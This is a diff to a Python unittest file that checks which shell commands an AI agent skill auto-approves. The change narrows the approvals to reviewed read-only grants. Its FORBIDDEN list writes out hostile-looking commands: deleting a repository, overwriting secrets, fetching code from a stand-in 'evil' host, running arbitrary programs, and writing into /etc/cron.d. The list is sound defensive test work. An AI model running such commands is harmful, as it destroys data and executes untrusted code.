@@ -127,39 +127,74 @@ class TestFrontmatter(unittest.TestCase):
         fm = frontmatter(self.skill_text)
         self.assertNotIn("disable-model-invocation", fm)
 
-    # `allowed-tools` AUTO-APPROVES; an unlisted command still runs after a
-    # prompt. So check both directions: what the workflow needs is approved,
-    # and what must never pass silently is not. `*` matches any characters.
-    NEEDED = ("actionlint", "make ci", "go version",
-              "bash ${CLAUDE_SKILL_DIR}/scripts/discover_ci_needs.sh .")
+    # `allowed-tools` AUTO-APPROVES; an unlisted command still runs after a prompt.
+    # Every grant is therefore an allow-list entry with a recorded reason: a pattern
+    # approves every command it matches, flags included, so a grant is safe only if
+    # no flag of that command writes files or runs a program.
+    REVIEWED = {
+        "bash ${CLAUDE_SKILL_DIR}/scripts/discover_ci_needs.sh*":
+            "this skill's own probe; find/grep/awk over the repo, writes nothing",
+        "go version*": "`go version` and `go version -m <file>` only print",
+    }
+    # Granted until 2026-12-07. Each one approves a command that writes or executes.
+    FORMER = ("actionlint*", "yq eval*", "go install*", "go test*", "go build*", "make*",
+              "gosec*", "govulncheck*", "docker build*")
     FORBIDDEN = (
         "gh api repos/acme/app -X DELETE",
         "gh api repos/acme/app/actions/secrets/TOKEN -X PUT -f encrypted_value=x",
-        "gh api repos/acme/app/dispatches -f event_type=deploy",
+        "make deploy-production",                       # any target of an untrusted repo
+        "make -f /tmp/evil.mk",
+        "yq eval -i '.on = \"push\"' .github/workflows/ci.yml",   # rewrites the file
+        "docker build -o type=local,dest=/ .",          # writes the host filesystem
+        "gosec -out /etc/cron.d/x ./...",
+        "actionlint -shellcheck=./evil.sh",             # runs the named program
+        "go test -exec ./evil ./...",
+        "go install example.com/evil@latest",
     )
+
+    def _patterns(self) -> list[str]:
+        line = re.search(r"^allowed-tools:\s*(.*)$", frontmatter(self.skill_text), re.M)
+        self.assertIsNotNone(line, "frontmatter has no allowed-tools")
+        return [t.strip()[len("Bash("):-1] for t in line.group(1).split(",")
+                if t.strip().startswith("Bash(")]
 
     def _approved(self, cmd: str) -> list[str]:
         import fnmatch
-        line = re.search(r"^allowed-tools:\s*(.*)$", frontmatter(self.skill_text), re.M)
-        self.assertIsNotNone(line, "frontmatter has no allowed-tools")
-        patterns = [t.strip()[len("Bash("):-1] for t in line.group(1).split(",")
-                    if t.strip().startswith("Bash(")]
-        self.assertGreater(len(patterns), 3, "allowed-tools did not parse")
-        return [p for p in patterns if fnmatch.fnmatchcase(cmd, p)]
+        return [p for p in self._patterns() if fnmatch.fnmatchcase(cmd, p)]
 
-    def test_workflow_commands_are_auto_approved(self) -> None:
-        for cmd in self.NEEDED:
+    def test_every_bash_grant_was_reviewed(self) -> None:
+        patterns = self._patterns()
+        self.assertTrue(patterns, "allowed-tools did not parse")
+        for p in patterns:
+            with self.subTest(grant=p):
+                self.assertIn(p, self.REVIEWED, "a new Bash grant needs a recorded review")
+                self.assertNotIn("*", p[:-1], "a `*` before the end absorbs other arguments")
+
+    def test_the_probe_and_go_version_are_auto_approved(self) -> None:
+        for cmd in ("go version", "bash ${CLAUDE_SKILL_DIR}/scripts/discover_ci_needs.sh ."):
             with self.subTest(cmd=cmd):
                 self.assertTrue(self._approved(cmd), f"{cmd!r} is not auto-approved")
 
-    def test_github_writes_are_not_auto_approved(self) -> None:
-        """`Bash(gh api repos/*)` approved every method on every repository —
-        delete, secret writes, workflow dispatch. The skill only ever READS
-        release tags, and an anchored pattern cannot exclude `-X`, so `gh api`
-        stays behind a prompt."""
+    def test_writes_and_execution_are_not_auto_approved(self) -> None:
+        """`make*`, `yq eval*`, `docker build*`, `gosec*` and `actionlint*` each approved
+        a command that writes files or runs an arbitrary program — measured for
+        `yq eval -i`, which rewrote a workflow in place. Running repo targets is still
+        part of validation; it now goes through the user's prompt."""
         for cmd in self.FORBIDDEN:
             with self.subTest(cmd=cmd):
                 self.assertFalse(self._approved(cmd), f"{cmd!r} is auto-approved")
+
+    def test_former_grants_are_rejected_by_the_review(self) -> None:
+        for p in self.FORMER:
+            with self.subTest(grant=p):
+                self.assertNotIn(p, self.REVIEWED)
+
+    def test_build_tagged_tests_are_a_rule_not_a_footnote(self) -> None:
+        """No file in this skill said `-tags` before round 4, so tagged integration tests
+        were never compiled by the core gate a generated workflow ran."""
+        self.assertIn("build-tag:<tag>", self.skill_text)
+        self.assertRegex(self.skill_text, r"go vet -tags=")
+        self.assertRegex(self.skill_text, r"--build-tags=")
 
     def test_go_version_rule_names_the_matrix_exception(self) -> None:
         """SKILL.md said "never hardcode Go version" while §13's library matrix
